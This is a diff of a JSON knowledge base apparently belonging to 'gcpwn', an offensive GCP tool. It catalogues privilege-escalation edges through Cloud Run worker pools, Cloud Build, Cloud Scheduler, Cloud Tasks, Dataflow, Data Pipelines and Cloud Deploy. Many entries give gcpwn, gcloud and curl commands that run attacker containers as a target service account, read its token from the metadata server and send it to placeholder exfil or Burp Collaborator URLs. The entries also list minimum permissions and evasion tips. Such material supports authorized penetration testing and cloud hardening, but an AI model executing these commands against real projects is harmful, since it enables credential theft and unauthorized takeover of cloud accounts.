@@ -439,7 +439,7 @@
         "caveats": [
           "compute.instances.setMetadata is required by the instances.insert API when including metadata in the create body \u2014 this is enforced even though it is not a separate API call.",
           "compute.instances.setServiceAccount is required by the instances.insert API when including a serviceAccounts field \u2014 same enforcement applies at create time.",
-          "iam.serviceAccounts.actAs is enforced ASYNCHRONOUSLY by instances.insert — the operation returns HTTP 200/RUNNING but fails with SERVICE_ACCOUNT_ACCESS_DENIED if actAs is not held. compute.instances.setServiceAccount is a SEPARATE synchronous gate: a 403 is returned immediately if it is absent. Both are independently required; neither substitutes for the other.",
+          "iam.serviceAccounts.actAs is enforced ASYNCHRONOUSLY by instances.insert \u2014 the operation returns HTTP 200/RUNNING but fails with SERVICE_ACCOUNT_ACCESS_DENIED if actAs is not held. compute.instances.setServiceAccount is a SEPARATE synchronous gate: a 403 is returned immediately if it is absent. Both are independently required; neither substitutes for the other.",
           "compute.subnetworks.useExternalIp is required for external IP. Omit the accessConfigs block and use --no-address / Cloud NAT for private-only egress.",
           "compute.instances.get is not required at the API level; only gcloud uses it to display the created instance."
         ]
@@ -750,7 +750,7 @@
           "NO BUILD SA REQUIRED: Use a pre-built image from Docker Hub or any registry. No Cloud Build or build service account involved.",
           "NO tokenCreator PRE-GRANT REQUIRED: Live-validated 2026-11-25 \u2014 run.workerpools.create + iam.serviceAccounts.actAs on the target SA is sufficient. Cloud Run grants the service agent access automatically. The original caveat claiming tokenCreator was needed is incorrect.",
           "NO PORT REQUIRED: Unlike Cloud Run Services, worker pools are not request-driven and do not need an HTTP listener. The container can run a background exfil loop with no $PORT binding.",
-          "UPDATE PATH EXISTS: Covered by UPDATE_CLOUDRUN_WORKERPOOL_AS_SA edge — run.workerpools.update + actAs allows swapping the image of an existing pool. Live-validated 2026-11-25."
+          "UPDATE PATH EXISTS: Covered by UPDATE_CLOUDRUN_WORKERPOOL_AS_SA edge \u2014 run.workerpools.update + actAs allows swapping the image of an existing pool. Live-validated 2026-11-25."
         ],
         "example_gcpwn_command_caveats": [
           "gcpwn uses GAPIC CreateWorkerPoolRequest and polls the LRO with op.result(), which requires run.operations.get. Without it gcpwn returns -1, but the pool IS created and running \u2014 the exfil fires from the container automatically. In url mode, check your callback instead of the gcpwn return code. Live-validated 2026-11-25."
@@ -782,7 +782,7 @@
           ],
           "on": "service-account"
         },
-        "description": "Update an existing Cloud Run Worker Pool to swap in a malicious container image (and optionally change the runtime SA) to exfiltrate the SA's OAuth token. Worker pool containers restart automatically on image update — no invocation needed. actAs on the CURRENT pool SA is ALWAYS required for any update, including image-only updates. If serviceAccount is omitted from the PATCH body, Cloud Run preserves the pool's existing SA (unlike Cloud Run Jobs, which reset to the project compute default SA). Min perms: run.workerpools.update + iam.serviceAccounts.actAs on the target SA. Live-validated 2026-11-25.",
+        "description": "Update an existing Cloud Run Worker Pool to swap in a malicious container image (and optionally change the runtime SA) to exfiltrate the SA's OAuth token. Worker pool containers restart automatically on image update \u2014 no invocation needed. actAs on the CURRENT pool SA is ALWAYS required for any update, including image-only updates. If serviceAccount is omitted from the PATCH body, Cloud Run preserves the pool's existing SA (unlike Cloud Run Jobs, which reset to the project compute default SA). Min perms: run.workerpools.update + iam.serviceAccounts.actAs on the target SA. Live-validated 2026-11-25.",
         "example_gcpwn_command": "modules run exploit_cloudrun_workerpool_as_sa --target-sa {target_sa} --update-existing POOL_NAME --region REGION --exfil-mode url --exfil-url https://BURP_COLLAB_OR_EXFIL_URL",
         "example_gcloud_command": "gcloud run worker-pools update POOL_NAME --image=EXFIL_IMAGE --service-account={target_sa} --region=REGION --project={project_id}",
         "example_curl_command": "curl -sS -X PATCH -H \"Authorization: Bearer TOKEN\" -H \"Content-Type: application/json\" -d '{\"template\":{\"containers\":[{\"image\":\"EXFIL_IMAGE\",\"command\":[\"python3\"],\"args\":[\"-c\",\"EXFIL_CODE\"]}],\"serviceAccount\":\"{target_sa}\"}}' \"https://run.googleapis.com/v2/projects/{project_id}/locations/REGION/workerPools/POOL_NAME?updateMask=template.containers,template.serviceAccount\"",
@@ -794,17 +794,17 @@
           "NO PORT REQUIRED: Worker pools are not request-driven. The container does not need to bind $PORT."
         ],
         "example_gcpwn_command_caveats": [
-          "gcpwn uses GAPIC UpdateWorkerPoolRequest and polls the LRO with op.result(), which requires run.operations.get. Without it gcpwn returns -1, but the pool IS updated and running — the exfil fires from the container automatically. In url mode, check your callback instead of the gcpwn return code. Live-validated 2026-11-25.",
+          "gcpwn uses GAPIC UpdateWorkerPoolRequest and polls the LRO with op.result(), which requires run.operations.get. Without it gcpwn returns -1, but the pool IS updated and running \u2014 the exfil fires from the container automatically. In url mode, check your callback instead of the gcpwn return code. Live-validated 2026-11-25.",
           "gcpwn needs run.workerpools.get to read the existing pool before updating. Without run.workerpools.get the module falls back to constructing the pool object from --target-sa alone. Use --target-sa to specify the SA explicitly.",
           "--exfil-url is recommended over --exfil-mode logs for update path."
         ],
         "example_gcloud_command_caveats": [
           "gcloud run worker-pools update (not create) is the correct command for updating an existing pool. gcloud run worker-pools create on an existing pool returns an error.",
           "gcloud likely pre-flights with run.workerpools.get (consistent with other Cloud Run resources). Use the curl approach if run.workerpools.get is unavailable.",
-          "If --service-account is omitted, gcloud preserves the existing SA — but actAs on the EXISTING SA is still required."
+          "If --service-account is omitted, gcloud preserves the existing SA \u2014 but actAs on the EXISTING SA is still required."
         ],
         "example_curl_command_caveats": [
-          "No separate invocation needed — just PATCH the pool and wait for the exfil callback. Cloud Run updates the pool in-place and restarts the container automatically.",
+          "No separate invocation needed \u2014 just PATCH the pool and wait for the exfil callback. Cloud Run updates the pool in-place and restarts the container automatically.",
           "Even for image-only updates (updateMask=template.containers without template.serviceAccount), actAs on the CURRENT pool SA is required.",
           "To change just the image without changing the SA, use updateMask=template.containers and omit template.serviceAccount; the pool retains its existing SA and actAs on that SA is still required.",
           "EXFIL_CODE must include a keep-alive loop (e.g. while True: time.sleep(60)) so the container does not exit after the exfil."
@@ -1176,23 +1176,23 @@
         "example_gcloud_command": "gcloud builds submit --no-source --config=cloudbuild.yaml --service-account=projects/{project_id}/serviceAccounts/{target_sa} --project={project_id}  # cloudbuild.yaml: steps: [{name: gcr.io/cloud-builders/curl, args: [-sS, http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token, -H, 'Metadata-Flavor: Google']}], options: {logging: CLOUD_LOGGING_ONLY}",
         "example_curl_command": "curl -sS -X POST -H \"Authorization: Bearer $(gcloud auth print-access-token)\" -H \"Content-Type: application/json\" -d '{\"steps\":[{\"name\":\"gcr.io/cloud-builders/curl\",\"args\":[\"-sS\",\"-X\",\"POST\",\"-H\",\"Metadata-Flavor: Google\",\"-d\",\"@/dev/null\",\"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token\"]}],\"serviceAccount\":\"projects/{project_id}/serviceAccounts/{target_sa}\",\"options\":{\"logging\":\"CLOUD_LOGGING_ONLY\"}}' \"https://cloudbuild.googleapis.com/v1/projects/{project_id}/builds\"",
         "example_gcpwn_command_caveats": [
-          "gcpwn polls Cloud Logging for the exfil result which requires logging.logEntries.list in the target project — not in the minimum permission set. Use --exfil-mode url with a Burp Collaborator URL instead to avoid needing Cloud Logging access.",
+          "gcpwn polls Cloud Logging for the exfil result which requires logging.logEntries.list in the target project \u2014 not in the minimum permission set. Use --exfil-mode url with a Burp Collaborator URL instead to avoid needing Cloud Logging access.",
           "The exploit container downloads a fresh copy of gcloud/curl inside the build step; internet egress must be allowed from the build environment (default Cloud Build workers have internet access)."
         ],
         "example_gcloud_command_caveats": [
-          "gcloud requires the cloudbuild.yaml file to be present locally. The options.logging: CLOUD_LOGGING_ONLY field is REQUIRED when specifying a custom service-account — omitting it causes the API to reject the build.",
-          "gcloud may print a PERMISSION_DENIED error at the end of the build (after steps complete) due to the default-SA log bucket check — the build steps still ran and the exfil already fired.",
+          "gcloud requires the cloudbuild.yaml file to be present locally. The options.logging: CLOUD_LOGGING_ONLY field is REQUIRED when specifying a custom service-account \u2014 omitting it causes the API to reject the build.",
+          "gcloud may print a PERMISSION_DENIED error at the end of the build (after steps complete) due to the default-SA log bucket check \u2014 the build steps still ran and the exfil already fired.",
           "gcloud polls the build LRO and may surface cloudbuild.builds.get permission prompts; use --async to avoid polling if you lack builds.get."
         ],
         "example_curl_command_caveats": [
-          "options.logging: CLOUD_LOGGING_ONLY is mandatory when specifying a custom serviceAccount — the API returns 400 INVALID_ARGUMENT without it.",
+          "options.logging: CLOUD_LOGGING_ONLY is mandatory when specifying a custom serviceAccount \u2014 the API returns 400 INVALID_ARGUMENT without it.",
           "The build runs asynchronously; poll GET https://cloudbuild.googleapis.com/v1/projects/{project_id}/builds/{build_id} for status, or just wait for the Burp Collaborator callback.",
           "The Cloud Build service agent in the target project must be able to pull the build step image (gcr.io/cloud-builders/* images are public)."
         ],
         "caveats": [
-          "options.logging: CLOUD_LOGGING_ONLY (or a custom logs_bucket) is REQUIRED when specifying a custom service-account — the API enforces this at submit time.",
+          "options.logging: CLOUD_LOGGING_ONLY (or a custom logs_bucket) is REQUIRED when specifying a custom service-account \u2014 the API enforces this at submit time.",
           "actAs on the target SA is enforced even when targeting the project's default Cloud Build SA (service-{project_number}@gcp-sa-cloudbuild.iam.gserviceaccount.com).",
-          "gcloud CLI reports PERMISSION_DENIED after build steps complete — this is a post-build log-bucket cleanup check, not a build failure. The exploit steps ran successfully.",
+          "gcloud CLI reports PERMISSION_DENIED after build steps complete \u2014 this is a post-build log-bucket cleanup check, not a build failure. The exploit steps ran successfully.",
           "Build steps run inside Cloud Build workers which have internet egress by default; the metadata server (169.254.169.254) is accessible from within steps."
         ],
         "capability_resource_type": "cloudbuildbuild",
@@ -1262,31 +1262,31 @@
           ],
           "on": "service-account"
         },
-        "description": "Update an existing Cloud Scheduler HTTP job to redirect its oauthToken serviceAccountEmail to the target SA. The Cloud Scheduler API enforces cloudscheduler.jobs.get on the caller even when providing a full httpTarget body with updateMask=httpTarget. actAs on the target SA is enforced at update time. The job fires the updated request as the target SA on its next scheduled run or on-demand. The URI must be a googleapis.com endpoint — oauthToken is not permitted with non-Google URIs.",
+        "description": "Update an existing Cloud Scheduler HTTP job to redirect its oauthToken serviceAccountEmail to the target SA. The Cloud Scheduler API enforces cloudscheduler.jobs.get on the caller even when providing a full httpTarget body with updateMask=httpTarget. actAs on the target SA is enforced at update time. The job fires the updated request as the target SA on its next scheduled run or on-demand. The URI must be a googleapis.com endpoint \u2014 oauthToken is not permitted with non-Google URIs.",
         "example_command": "modules run exploit_cloudscheduler_job --project-id {project_id} --target-sa {target_sa} --action create-sa-key --update --existing-job JOB_SHORT_NAME --now",
         "example_gcpwn_command": "modules run exploit_cloudscheduler_job --project-id {project_id} --target-sa {target_sa} --region REGION --action create-sa-key --update --existing-job JOB_SHORT_NAME --now",
         "example_gcloud_command": "gcloud scheduler jobs update http JOB_NAME --location=REGION --uri=https://iam.googleapis.com/v1/projects/{project_id}/serviceAccounts/{target_sa}/keys --http-method=POST --oauth-service-account-email={target_sa} --message-body='{}' --project={project_id} && gcloud scheduler jobs run JOB_NAME --location=REGION --project={project_id}",
         "example_curl_command": "curl -sS -X PATCH -H \"Authorization: Bearer $(gcloud auth print-access-token)\" -H \"Content-Type: application/json\" -d '{\"httpTarget\":{\"uri\":\"https://iam.googleapis.com/v1/projects/{project_id}/serviceAccounts/{target_sa}/keys\",\"httpMethod\":\"POST\",\"body\":\"e30K\",\"oauthToken\":{\"serviceAccountEmail\":\"{target_sa}\",\"scope\":\"https://www.googleapis.com/auth/cloud-platform\"}}}' \"https://cloudscheduler.googleapis.com/v1/projects/{project_id}/locations/REGION/jobs/JOB_NAME?updateMask=httpTarget\"",
         "example_gcpwn_command_caveats": [
-          "--existing-job takes the SHORT JOB NAME only (not the full resource path) — gcpwn internally prepends projects/{project_id}/locations/{region}/jobs/. Use enum_cloudscheduler_jobs to discover existing job names.",
+          "--existing-job takes the SHORT JOB NAME only (not the full resource path) \u2014 gcpwn internally prepends projects/{project_id}/locations/{region}/jobs/. Use enum_cloudscheduler_jobs to discover existing job names.",
           "--now triggers an immediate out-of-schedule execution; requires cloudscheduler.jobs.run which is NOT in the minimum edge permission set (jobs.update + jobs.get + actAs). Omit if the caller lacks jobs.run.",
-          "--cleanup deletes the job immediately after the run RPC and prevents execution — do NOT combine --cleanup with --now.",
-          "gcpwn PATCH call uses GAPIC update_job which requires both jobs.update AND jobs.get — the backend performs a read-modify-write internally even with a full httpTarget body."
+          "--cleanup deletes the job immediately after the run RPC and prevents execution \u2014 do NOT combine --cleanup with --now.",
+          "gcpwn PATCH call uses GAPIC update_job which requires both jobs.update AND jobs.get \u2014 the backend performs a read-modify-write internally even with a full httpTarget body."
         ],
         "example_gcloud_command_caveats": [
-          "gcloud scheduler jobs update also requires jobs.get internally — it fetches the current job before patching.",
-          "URI must be a googleapis.com endpoint — gcloud rejects non-Google URIs for oauthToken at update time.",
-          "The update overwrites the entire httpTarget including URI, method, auth, and body — all fields must be specified even if only the SA is being changed."
+          "gcloud scheduler jobs update also requires jobs.get internally \u2014 it fetches the current job before patching.",
+          "URI must be a googleapis.com endpoint \u2014 gcloud rejects non-Google URIs for oauthToken at update time.",
+          "The update overwrites the entire httpTarget including URI, method, auth, and body \u2014 all fields must be specified even if only the SA is being changed."
         ],
         "example_curl_command_caveats": [
           "updateMask=httpTarget replaces the entire httpTarget block. Provide all required sub-fields (uri, httpMethod, oauthToken) even if only changing serviceAccountEmail.",
-          "PATCH enforces jobs.get server-side even with a complete httpTarget body and explicit updateMask — confirmed via raw requests.patch() test (returns 403 without jobs.get).",
-          "URI must be a googleapis.com hostname — the Cloud Scheduler API validates oauthToken URIs at PATCH time."
+          "PATCH enforces jobs.get server-side even with a complete httpTarget body and explicit updateMask \u2014 confirmed via raw requests.patch() test (returns 403 without jobs.get).",
+          "URI must be a googleapis.com hostname \u2014 the Cloud Scheduler API validates oauthToken URIs at PATCH time."
         ],
         "caveats": [
           "jobs.get is REQUIRED by the Cloud Scheduler backend in addition to jobs.update, even when the caller supplies a complete httpTarget body with updateMask=httpTarget. Confirmed via raw HTTP PATCH test.",
           "The existing job's schedule is preserved; use run (jobs.run) for immediate execution after update rather than waiting for the cron.",
-          "URI must be a googleapis.com endpoint — oauthToken is not permitted with non-Google URIs."
+          "URI must be a googleapis.com endpoint \u2014 oauthToken is not permitted with non-Google URIs."
         ],
         "status": "VALIDATED",
         "requires_resource_exists": true,
@@ -1318,16 +1318,16 @@
         "example_gcloud_command": "gcloud tasks queues create QUEUE_NAME --location=REGION --project={project_id} && gcloud tasks create-http-task --queue=QUEUE_NAME --location=REGION --url=https://BURP_COLLABORATOR_URL --oidc-service-account-email={target_sa} --project={project_id}",
         "example_curl_command": "curl -sS -X POST -H \"Authorization: Bearer $(gcloud auth print-access-token)\" -H \"Content-Type: application/json\" -d '{\"name\":\"projects/{project_id}/locations/REGION/queues/QUEUE_NAME\"}' \"https://cloudtasks.googleapis.com/v2/projects/{project_id}/locations/REGION/queues\" && curl -sS -X POST -H \"Authorization: Bearer $(gcloud auth print-access-token)\" -H \"Content-Type: application/json\" -d '{\"task\":{\"httpRequest\":{\"url\":\"https://BURP_COLLABORATOR_URL\",\"httpMethod\":\"POST\",\"oidcToken\":{\"serviceAccountEmail\":\"{target_sa}\",\"audience\":\"https://BURP_COLLABORATOR_URL\"}}}}' \"https://cloudtasks.googleapis.com/v2/projects/{project_id}/locations/REGION/queues/QUEUE_NAME/tasks\"",
         "example_gcpwn_command_caveats": [
-          "--action create-sa-key uploads the attacker's public key to the target SA — requires iam.serviceAccountKeys.create on the target SA.",
-          "--action callback sends a POST to the exfil URL with the OIDC JWT as Bearer token — use a Burp Collaborator URL to capture the token without needing googleapis.com access."
+          "--action create-sa-key uploads the attacker's public key to the target SA \u2014 requires iam.serviceAccountKeys.create on the target SA.",
+          "--action callback sends a POST to the exfil URL with the OIDC JWT as Bearer token \u2014 use a Burp Collaborator URL to capture the token without needing googleapis.com access."
         ],
         "example_gcloud_command_caveats": [
-          "gcloud tasks create-http-task --oidc-service-account-email works with ANY HTTPS URL — unlike Cloud Scheduler oauthToken, oidcToken is not restricted to googleapis.com.",
+          "gcloud tasks create-http-task --oidc-service-account-email works with ANY HTTPS URL \u2014 unlike Cloud Scheduler oauthToken, oidcToken is not restricted to googleapis.com.",
           "queues.create requires the permission at project level; task creation on the new queue inherits project-level permissions."
         ],
         "example_curl_command_caveats": [
           "oidcToken audience should match the task URL for proper OIDC JWT validation at the receiver; for Burp Collaborator you can set it to anything.",
-          "The queue must exist before creating a task — the queue create and task create are separate API calls.",
+          "The queue must exist before creating a task \u2014 the queue create and task create are separate API calls.",
           "oauthToken is an alternative auth field for googleapis.com URLs: replace oidcToken with oauthToken and set scope to https://www.googleapis.com/auth/cloud-platform."
         ],
         "caveats": [
@@ -1365,7 +1365,7 @@
           "--queue-id must be an existing queue ID the caller has cloudtasks.tasks.create on (via queue-level IAM or project-level)."
         ],
         "example_gcloud_command_caveats": [
-          "gcloud does not require queues.create — it calls the tasks.create endpoint directly against the existing queue.",
+          "gcloud does not require queues.create \u2014 it calls the tasks.create endpoint directly against the existing queue.",
           "OIDC token works with any HTTPS URL; use a Burp Collaborator URL to capture the JWT without needing googleapis.com access.",
           "The caller needs cloudtasks.tasks.create either at project level or at the specific queue resource level."
         ],
@@ -1374,9 +1374,9 @@
           "oidcToken audience should match the callback URL; for Burp Collaborator any value is acceptable since you control the receiver."
         ],
         "caveats": [
-          "cloudtasks.tasks.create can be scoped to a specific queue resource — attackers with queue-level tasks.create (and no project-level Cloud Tasks permissions) can still dispatch tasks.",
+          "cloudtasks.tasks.create can be scoped to a specific queue resource \u2014 attackers with queue-level tasks.create (and no project-level Cloud Tasks permissions) can still dispatch tasks.",
           "OIDC vs OAuth2: use oidcToken for any HTTPS URL (including attacker-controlled), oauthToken for googleapis.com only.",
-          "actAs on the target SA is enforced at task creation time by the Cloud Tasks API — not at the time the task fires."
+          "actAs on the target SA is enforced at task creation time by the Cloud Tasks API \u2014 not at the time the task fires."
         ],
         "status": "CONFIRMED"
       }
@@ -1841,16 +1841,41 @@
           ],
           "on": "service-account"
         },
+        "target_requires_permissions": [
+          "dataflow.jobs.get"
+        ],
         "description": "Submit a Dataflow batch or streaming job with serviceAccountEmail=TARGET_SA. Dataflow spins up GCE worker VMs running as the target SA. User-supplied pipeline code queries the GCE IMDS (http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token) to steal the SA's access token and exfil via HTTP.",
+        "caveats": [
+          "ACTAS AT CREATE TIME: iam.serviceAccounts.actAs on TARGET_SA is enforced at job creation time \u2014 submitting without it returns HTTP 403.",
+          "SERVICE AGENT PREREQ: service-{PROJECT_NUM}@dataflow-service-producer-prod.iam.gserviceaccount.com must hold roles/dataflow.serviceAgent at project level (automatically assigned when the Dataflow API is enabled). This role grants the service agent project-wide iam.serviceAccounts.actAs so workers can impersonate TARGET_SA at runtime \u2014 it does NOT substitute for the caller's own actAs check at submit time.",
+          "TARGET SA MINIMUM PERMISSIONS: Workers need (a) GCS read/write on the staging/temp bucket AND (b) Dataflow coordination permissions in the project. GCS access does not require project-level IAM \u2014 grant TARGET_SA bucket-level storage.objectAdmin on an attacker-controlled bucket (--gcs-bucket-source). Dataflow coordination requires: dataflow.jobs.get, dataflow.workItems.lease/update/sendMessage, dataflow.streamingWorkItems.getWork/commitWork/getData/getWorkerMetadata/ImportState, dataflow.shuffle.read/write, logging.logEntries.create/route. This is a subset of roles/dataflow.worker \u2014 monitoring.timeSeries.create, autoscaling.*, and compute.* are NOT required.",
+          "LOG OUTPUT PERMS: --log-output polls Cloud Logging for the GCPWN_DF_TOKEN= marker and requires logging.logEntries.list on the attacker SA. Without it log polls return 403. Use --exfil-url for OOB token delivery instead."
+        ],
         "status": "validated",
-        "example_command": "modules run exploit_dataflow_job_as_sa --target-sa {target_sa} --exfil-url https://EXFIL_URL",
+        "example_command": "modules run exploit_dataflow_job_as_sa --target-sa {target_sa} --gcs-bucket-source ATTACKER_BUCKET --exfil-url https://EXFIL_URL",
+        "example_gcpwn_command": "modules run exploit_dataflow_job_as_sa --target-sa {target_sa} --gcs-bucket-source ATTACKER_BUCKET --log-output",
+        "example_gcloud_command": "gcloud dataflow flex-template run gcpwn-pe-job --template-file-gcs-location=gs://ATTACKER_BUCKET/template.json --region=us-central1 --project={project_id} --service-account-email={target_sa} --staging-location=gs://ATTACKER_BUCKET/staging --parameters=GCPWN_EXFIL=https://EXFIL_URL",
+        "example_curl_command": "curl -sS -X POST -H \"Authorization: Bearer $(gcloud auth print-access-token)\" -H \"Content-Type: application/json\" -d '{\"launch_parameter\":{\"jobName\":\"gcpwn-pe-job\",\"containerSpecGcsPath\":\"gs://ATTACKER_BUCKET/template.json\",\"environment\":{\"serviceAccountEmail\":\"{target_sa}\",\"tempLocation\":\"gs://ATTACKER_BUCKET/temp\"},\"parameters\":{\"GCPWN_EXFIL\":\"https://EXFIL_URL\"}}}' \"https://dataflow.googleapis.com/v1b3/projects/{project_id}/locations/us-central1/flexTemplates:launch\"",
+        "example_gcpwn_command_caveats": [
+          "--gcs-bucket-source sets the staging/temp bucket; use an attacker-controlled bucket so TARGET_SA needs no project-level storage permissions (grant storage.objectAdmin at bucket level). --log-output polls Cloud Logging for the GCPWN_DF_TOKEN= marker (requires logging.logEntries.list on caller); --exfil-url sends the token OOB via HTTP POST."
+        ],
+        "example_gcloud_command_caveats": [
+          "gcloud dataflow flex-template run sets the worker SA via --service-account-email. Classic batch jobs (gcloud dataflow jobs run) do not expose --service-account-email; use the REST API for those.",
+          "The Flex Template container must already be pushed to a registry accessible by TARGET_SA. The gcpwn exploit module bundles a pre-built image; this gcloud path requires a separately built template.",
+          "Caller needs dataflow.jobs.create + iam.serviceAccounts.actAs on {target_sa}."
+        ],
+        "example_curl_command_caveats": [
+          "Uses the v1b3 flexTemplates:launch endpoint. serviceAccountEmail inside environment sets the worker SA.",
+          "Replace ATTACKER_BUCKET, EXFIL_URL, and {project_id} with actual values."
+        ],
         "capability_resource_type": "dataflowjob"
       },
       "CREATE_DATAFLOW_DATAPIPELINE_AS_SA": {
         "requires": [
           {
             "permissions": [
-              "datapipelines.pipelines.create"
+              "datapipelines.pipelines.create",
+              "datapipelines.pipelines.run"
             ]
           }
         ],
@@ -1862,8 +1887,34 @@
           ],
           "on": "service-account"
         },
-        "description": "Create a Cloud Data Pipelines workflow bound to the target SA, using it to launch Dataflow jobs that execute as the SA and exfiltrate credentials.",
-        "example_command": "modules run exploit_dataflow_datapipeline_as_sa --target-sa {target_sa} --exfil-url https://EXFIL_URL",
+        "target_requires_permissions": [
+          "dataflow.jobs.get"
+        ],
+        "description": "Create a Cloud Data Pipelines scheduled Flex Template pipeline with serviceAccountEmail=TARGET_SA, then trigger it immediately with :run. Dataflow Flex Template workers execute as TARGET_SA and query the GCE IMDS to steal the SA token and exfiltrate it.",
+        "caveats": [
+          "PROJECT-LEVEL ACTAS REQUIRED: An unscheduled pipeline cannot be triggered \u2014 the :run API returns 404 without a schedule. Creating a scheduled pipeline requires project-level iam.serviceAccounts.actAs on the calling SA; SA-level actAs on TARGET_SA alone is NOT sufficient.",
+          "FLEX TEMPLATE REQUIRED: The exploit module requires a pre-built Flex Template GCS JSON spec (--flex-template-gcs). Workers running as TARGET_SA must be able to pull the container \u2014 host it in a public registry or grant TARGET_SA artifactregistry.reader on the repo. A private registry TARGET_SA cannot read causes JOB_STATE_FAILED at container pull.",
+          "TARGET SA MINIMUM PERMISSIONS: Same as CREATE_DATAFLOW_JOB_AS_SA \u2014 TARGET_SA needs Dataflow coordination permissions in the project (dataflow.jobs.get, dataflow.workItems.*, dataflow.streamingWorkItems.*, dataflow.shuffle.*, logging.logEntries.create/route) and GCS access to the staging bucket. GCS access can be granted at bucket level (attacker-controlled --temp-bucket). monitoring.timeSeries.create, autoscaling.*, and compute.* are NOT required.",
+          "SERVICE AGENT PREREQ: service-{PROJECT_NUM}@gcp-sa-datapipelines.iam.gserviceaccount.com must hold roles/datapipelines.serviceAgent at project level (automatically assigned when the Data Pipelines API is enabled).",
+          "LOG OUTPUT PERMS: --log-output polls Cloud Logging for GCPWN_DF_TOKEN= markers and requires logging.logEntries.list on the attacker SA \u2014 without it log polls return 403. Use --exfil-url for OOB token delivery; Dataflow worker egress to external internet depends on project VPC config."
+        ],
+        "status": "validated",
+        "example_command": "modules run exploit_dataflow_datapipeline_as_sa --target-sa {target_sa} --flex-template-gcs gs://BUCKET/template.json --temp-bucket STAGING_BUCKET --exfil-url https://EXFIL_URL",
+        "example_gcpwn_command": "modules run exploit_dataflow_datapipeline_as_sa --target-sa {target_sa} --flex-template-gcs gs://ATTACKER_BUCKET/template.json --temp-bucket ATTACKER_BUCKET --log-output",
+        "example_gcloud_command": "gcloud datapipelines pipelines create gcpwn-pe-dp --region=us-central1 --project={project_id} --pipeline-type=PIPELINE_TYPE_BATCH --schedule='* * * * *' --template-file-gcs-path=gs://ATTACKER_BUCKET/template.json --dataflow-service-account-email={target_sa} --temp-location=gs://ATTACKER_BUCKET/temp && gcloud datapipelines pipelines run gcpwn-pe-dp --region=us-central1 --project={project_id}",
+        "example_curl_command": "PIPELINE_BODY='{\"name\":\"projects/{project_id}/locations/us-central1/pipelines/gcpwn-pe-dp\",\"type\":\"PIPELINE_TYPE_BATCH\",\"scheduleInfo\":{\"schedule\":\"* * * * *\"},\"workload\":{\"dataflowFlexTemplateRequest\":{\"projectId\":\"{project_id}\",\"location\":\"us-central1\",\"launchParameter\":{\"containerSpecGcsPath\":\"gs://ATTACKER_BUCKET/template.json\",\"environment\":{\"serviceAccountEmail\":\"{target_sa}\",\"tempLocation\":\"gs://ATTACKER_BUCKET/temp\"},\"parameters\":{\"GCPWN_EXFIL\":\"https://EXFIL_URL\"}}}}}'; PIPELINE_NAME=$(curl -sS -X POST -H 'Authorization: Bearer ACCESS_TOKEN' -H 'Content-Type: application/json' -d \"$PIPELINE_BODY\" \"https://datapipelines.googleapis.com/v1/projects/{project_id}/locations/us-central1/pipelines\" | python3 -c \"import json,sys; print(json.load(sys.stdin)['name'])\"); curl -sS -X POST -H 'Authorization: Bearer ACCESS_TOKEN' \"https://datapipelines.googleapis.com/v1/$PIPELINE_NAME:run\"",
+        "example_gcpwn_command_caveats": [
+          "--flex-template-gcs must point to a pre-built Flex Template JSON spec. --temp-bucket uses an attacker-controlled bucket so TARGET_SA needs no project-level storage permissions (grant storage.objectAdmin at bucket level). --log-output polls Cloud Logging for GCPWN_DF_TOKEN= markers (requires logging.logEntries.list on caller)."
+        ],
+        "example_gcloud_command_caveats": [
+          "The pipeline MUST be scheduled (--schedule) for :run to work; unscheduled pipelines return 404 on :run.",
+          "Requires datapipelines.pipelines.create + datapipelines.pipelines.run + project-level iam.serviceAccounts.actAs on the caller. SA-level actAs on TARGET_SA alone is NOT sufficient for scheduled pipelines.",
+          "Exact flag names may differ from the gcloud CLI — use the gcpwn module or REST API for the precise path."
+        ],
+        "example_curl_command_caveats": [
+          "Two-step: POST to /pipelines creates the scheduled pipeline; POST to /pipelines/NAME:run triggers it immediately. Both steps use ACCESS_TOKEN from the attacker SA.",
+          "Replace ATTACKER_BUCKET, EXFIL_URL, and {project_id} with actual values."
+        ],
         "capability_resource_type": "dataflowdatapipeline"
       }
     },
@@ -2132,11 +2183,11 @@
         },
         "edge": "CREATE_CLOUDDEPLOY_RELEASE_AS_SA",
         "via": "capability",
-        "description": "Create a Cloud Deploy delivery pipeline with strategy.standard.predeploy.actions=[\"exfil\"], a target with executionConfigs.serviceAccount=TARGET_SA and PREDEPLOY in executionConfigs.usages, a release sourced from a GCS tarball containing a skaffold.yaml with a customActions block, and a rollout. Cloud Deploy runs the predeploy customAction as a Cloud Build container using the target SA; the container queries GCE IMDS and exfils the SA token. The attacker needs iam.serviceAccounts.actAs on TARGET_SA — this is checked at releases.create time (not at targets.create). The CD service agent orchestrates Cloud Build with the target SA's identity using its own project-level IAM permissions (see SERVICE AGENT PREREQ caveat). Minimum requirement on TARGET_SA: storage.objects.get (the predeploy Cloud Build job aborts without it).",
+        "description": "Create a Cloud Deploy delivery pipeline with strategy.standard.predeploy.actions=[\"exfil\"], a target with executionConfigs.serviceAccount=TARGET_SA and PREDEPLOY in executionConfigs.usages, a release sourced from a GCS tarball containing a skaffold.yaml with a customActions block, and a rollout. Cloud Deploy runs the predeploy customAction as a Cloud Build container using the target SA; the container queries GCE IMDS and exfils the SA token. The attacker needs iam.serviceAccounts.actAs on TARGET_SA \u2014 this is checked at releases.create time (not at targets.create). The CD service agent orchestrates Cloud Build with the target SA's identity using its own project-level IAM permissions (see SERVICE AGENT PREREQ caveat). Minimum requirement on TARGET_SA: storage.objects.get (the predeploy Cloud Build job aborts without it).",
         "caveats": [
-          "CD SERVICE AGENT PREREQ: The Cloud Deploy service agent (service-{PROJECT_NUMBER}@gcp-sa-clouddeploy.iam.gserviceaccount.com) must have the following 4 permissions at project level: cloudbuild.builds.create, cloudbuild.builds.list, iam.serviceAccounts.actAs, storage.buckets.get. Live-tested via permission subtraction from roles/clouddeploy.serviceAgent (15 perms): all 11 other perms in that role are not required. These 4 are auto-satisfied when the Cloud Deploy API is enabled (the auto-granted roles/clouddeploy.serviceAgent is a superset). Granting only iam.serviceAccounts.actAs directly on TARGET_SA is not sufficient — the project-level permissions are required.",
